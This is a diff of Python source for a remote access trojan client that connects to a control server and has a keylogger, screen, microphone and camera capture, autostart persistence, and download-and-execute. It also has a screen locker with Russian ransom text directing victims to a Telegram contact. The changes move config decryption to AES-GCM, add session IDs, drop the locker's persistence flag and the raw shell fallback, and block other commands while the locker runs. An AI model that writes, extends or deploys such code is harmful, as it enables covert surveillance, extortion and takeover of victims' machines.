@@ -1,7 +1,9 @@
-import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, tempfile
+import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, tempfile, secrets
 import platform, getpass, shutil, re, random, io, queue, uuid, string
 import urllib.request
 from concurrent.futures import ThreadPoolExecutor
+
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
 
 print("[BOOT] Starting client...", flush=True)
 
@@ -52,10 +54,12 @@ CFG_KEY = "CFG_KEY"
 
 def get_config():
     try:
-        decoded = base64.b64decode(CFG_B64.encode()).decode()
-        result = "".join(chr(ord(ch) ^ ord(CFG_KEY[i % len(CFG_KEY)])) for i, ch in enumerate(decoded))
-        return json.loads(result)
-    except Exception as e: 
+        raw = base64.b64decode(CFG_B64)
+        nonce, ct = raw[:12], raw[12:]
+        key = base64.b64decode(CFG_KEY)
+        pt = AESGCM(key).decrypt(nonce, ct, None)
+        return json.loads(pt.decode("utf-8"))
+    except Exception as e:
         print(f"[FATAL] Config decode error: {e}", flush=True)
         return None
 
@@ -84,7 +88,8 @@ except:
 pc_name = socket.gethostname().replace(" ", "")[:10]
 HWID = f"{pc_name}_{mac}"
 
-CLIENT_ID = f"{LICENSE_ID}__{HWID}"
+SESSION_ID = secrets.token_hex(4)
+CLIENT_ID = f"{LICENSE_ID}__{HWID}_{SESSION_ID}"
 
 print(f"[BOOT] Server: {SERVER_WS}", flush=True)
 print(f"[BOOT] ID: {CLIENT_ID}", flush=True)
@@ -98,11 +103,12 @@ _send_queue = queue.Queue(maxsize=100)
 _stream_stop_event = threading.Event()
 _mic_stop_event = threading.Event()
 _cam_stop_event = threading.Event()
-_voice_stop_event = threading.Event()
 
 _kl_running = False
 _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
+
+_locker_active = False
 
 SCREAMER_B64 = (
     "data:image/jpeg;base64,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"
@@ -301,20 +307,12 @@ def run_screamer():
         except: pass
     threading.Thread(target=_show, daemon=True).start()
 
-# ============================================================
-#  ВИНЛОКЕР
-# ============================================================
 _F12_EXIT_COUNT = 3
 _F12_TIMEOUT_MS = 1500
 _DELAY_RED = 1500
 _DELAY_REAPER = 3000
 _MAX_WRONG_ATTEMPTS = 5
 _DESTROY_COUNTDOWN = 10
-
-_LOCKER_FLAG_PATH = os.path.join(
-    os.environ.get("APPDATA") or tempfile.gettempdir(),
-    "WindowsUpdateCache", ".locker_state"
-)
 
 _DEFAULT_LOCKER_TEXT = (
     "Упс! Вы подверглись масштабной хакерской атаке и теперь ваш компьютер "
@@ -327,30 +325,6 @@ _DEFAULT_LOCKER_TEXT = (
     "Для разблокировки свяжитесь с @Nikt0sarik (Telegram)"
 )
 _DEFAULT_TG = "@Nikt0sarik"
-
-def _set_locker_flag(password, text=None, tg=None):
-    try:
-        os.makedirs(os.path.dirname(_LOCKER_FLAG_PATH), exist_ok=True)
-        with open(_LOCKER_FLAG_PATH, "w", encoding="utf-8") as f:
-            json.dump({"password": password, "text": text, "tg": tg}, f)
-    except Exception:
-        pass
-
-def _clear_locker_flag():
-    try:
-        if os.path.exists(_LOCKER_FLAG_PATH):
-            os.remove(_LOCKER_FLAG_PATH)
-    except Exception:
-        pass
-
-def _read_locker_flag():
-    try:
-        if not os.path.exists(_LOCKER_FLAG_PATH):
-            return None
-        with open(_LOCKER_FLAG_PATH, "r", encoding="utf-8") as f:
-            return json.load(f)
-    except Exception:
-        return None
 
 _REAPER_ART = r"""
            ;::::;
@@ -601,7 +575,6 @@ class LockerStage:
     def emergency_exit(self):
         unblock_hotkeys()
         reset_sas_block()
-        _clear_locker_flag()
         try: self.root.destroy()
         except Exception: pass
         os._exit(0)
@@ -750,7 +723,6 @@ class LockerStage:
     def unlocked_exit(self):
         unblock_hotkeys()
         reset_sas_block()
-        _clear_locker_flag()
         try: self.root.destroy()
         except Exception: pass
         os._exit(0)
@@ -803,7 +775,6 @@ class LockerStage:
     def reboot_pc(self):
         unblock_hotkeys()
         reset_sas_block()
-        _clear_locker_flag()
         try: self.root.destroy()
         except Exception: pass
         os.system("shutdown /r /t 0")
@@ -811,7 +782,11 @@ class LockerStage:
 
 
 def run_locker(password, text=None, tg=None):
-    _set_locker_flag(password, text, tg)
+    global _locker_active
+    if _locker_active:
+        return
+    _locker_active = True
+
     apply_sas_block()
     try: block_hotkeys()
     except Exception: pass
@@ -820,6 +795,7 @@ def run_locker(password, text=None, tg=None):
         stage = LockerStage(password, text, tg)
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[LOCKER] init error: {e}"})
+        _locker_active = False
         return
 
     def goto_eye():
@@ -834,9 +810,6 @@ def run_locker(password, text=None, tg=None):
     goto_eye()
     stage.root.mainloop()
 
-# ============================================================
-#  МЫШЬ, КЛАВА, КОМАНДЫ
-# ============================================================
 def handle_mouse_command(cmd_data):
     action = cmd_data.get("action")
     x = cmd_data.get("x")
@@ -861,15 +834,6 @@ def handle_keyboard_command(cmd_data):
     try:
         keyboard.press_and_release(key)
     except: pass
-
-def _run_cmd_shell(cmd):
-    try:
-        flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
-        full = f'chcp 65001>nul & {cmd}'
-        r = subprocess.check_output(full, shell=True, stderr=subprocess.STDOUT, timeout=15, creationflags=flags)
-        send_ws_json({"type": "log", "text": r.decode("utf-8", errors="replace")})
-    except Exception as e: 
-        send_ws_json({"type": "log", "text": f"Ошибка команды: {e}"})
 
 def sys_info(cmd):
     if not psutil:
@@ -903,10 +867,10 @@ def kill_proc(pid):
 def download_and_run(url, filename):
     try:
         filename = os.path.basename(filename.strip()) or "file.exe"
-        send_ws_json({"type": "log", "text": f"[DL] url={url} name={filename}"})
+        send_ws_json({"type": "log", "text": f"[DL] url={url[:80]} name={filename}"})
 
         if not url.startswith("http://") and not url.startswith("https://"):
-            send_ws_json({"type": "log", "text": f"[DL] BAD URL (not absolute): {url!r}"})
+            send_ws_json({"type": "log", "text": "[DL] BAD URL (not absolute)"})
             return
 
         appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
@@ -914,7 +878,17 @@ def download_and_run(url, filename):
         os.makedirs(save_dir, exist_ok=True)
         path = os.path.join(save_dir, filename)
 
-        send_ws_json({"type": "log", "text": f"[DL] downloading -> {path}"})
+        try:
+            self_exe = os.path.abspath(sys.executable) if getattr(sys, "frozen", False) else None
+            if self_exe and os.path.abspath(path) == self_exe:
+                send_ws_json({"type": "log", "text": "[DL] refusing to run self"})
+                return
+            if self_exe and os.path.basename(filename).lower() == os.path.basename(self_exe).lower():
+                send_ws_json({"type": "log", "text": "[DL] refusing to run same-named exe"})
+                return
+        except Exception:
+            pass
+
         req = urllib.request.Request(url, headers={"User-Agent": "KARA/1.0"})
         with urllib.request.urlopen(req, timeout=60) as r, open(path, "wb") as f:
             shutil.copyfileobj(r, f)
@@ -922,7 +896,7 @@ def download_and_run(url, filename):
         size = os.path.getsize(path)
         send_ws_json({"type": "log", "text": f"[DL] saved {path} ({size} bytes)"})
         if size < 100:
-            send_ws_json({"type": "log", "text": f"[DL] suspiciously small — probably error page"})
+            send_ws_json({"type": "log", "text": "[DL] suspiciously small — probably error page"})
             return
 
         ext = os.path.splitext(filename)[1].lower()
@@ -931,7 +905,7 @@ def download_and_run(url, filename):
             send_ws_json({"type": "log", "text": f"[DL] ShellExecuteW={result}"})
             if result <= 32:
                 subprocess.Popen(f'start "" "{path}"', shell=True)
-                send_ws_json({"type": "log", "text": "[DL] fallback start used"})
+                send_ws_json({"type": "log", "text": "[DL] fallback start"})
         elif ext == ".py":
             pythonw = sys.executable.replace("python.exe", "pythonw.exe")
             if not os.path.exists(pythonw): pythonw = "pythonw.exe"
@@ -1224,6 +1198,8 @@ def toggle_taskmgr():
 
 def kill_rat():
     remove_autostart()
+    unblock_hotkeys()
+    reset_sas_block()
     try:
         exe_path = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(__file__)
         if os.path.exists(exe_path):
@@ -1235,6 +1211,12 @@ def handle_command(cmd):
     parts = cmd.split(" ", 1)
     name = parts[0].lower()
     args = parts[1] if len(parts) > 1 else ""
+
+    send_ws_json({"type": "log", "text": f"[CMD] {name} {args[:100]}"})
+
+    if _locker_active and name not in ("unlock_pc", "kill_client", "kill_rat"):
+        send_ws_json({"type": "log", "text": "[CMD] ignored — locker active"})
+        return
 
     if name == "stream":
         p = args.split()
@@ -1279,13 +1261,15 @@ def handle_command(cmd):
     elif name == "unlock_pc":
         unblock_hotkeys()
         reset_sas_block()
-        _clear_locker_flag()
         os._exit(0)
 
     elif name == "make_critical": make_critical()
     elif name == "toggle_taskmgr": toggle_taskmgr()
     elif name == "kill_rat": kill_rat()
-    elif name == "kill_client": os._exit(0)
+    elif name == "kill_client":
+        unblock_hotkeys()
+        reset_sas_block()
+        os._exit(0)
     
     elif name == "sound_on": set_system_mute(False)
     elif name == "sound_off": set_system_mute(True)
@@ -1308,7 +1292,7 @@ def handle_command(cmd):
             filename, b64 = args.split("|||", 1)
             threading.Thread(target=run_file_b64, args=(filename, b64), daemon=True).start()
     else:
-        threading.Thread(target=_run_cmd_shell, args=(cmd,), daemon=True).start()
+        send_ws_json({"type": "log", "text": f"[CMD] unknown command: {name}"})
 
 async def connect():
     global ws_conn, ws_loop
@@ -1357,14 +1341,9 @@ async def connect():
 
 if __name__ == "__main__":
     install_autostart()
-
-    _pending = _read_locker_flag()
-    if _pending:
-        threading.Thread(
-            target=run_locker,
-            args=(_pending.get("password"), _pending.get("text"), _pending.get("tg")),
-            daemon=True
-        ).start()
-
+    try:
+        reset_sas_block()
+    except Exception:
+        pass
     threading.Thread(target=lambda: asyncio.run(connect()), daemon=True).start()
     while True: time.sleep(3600)
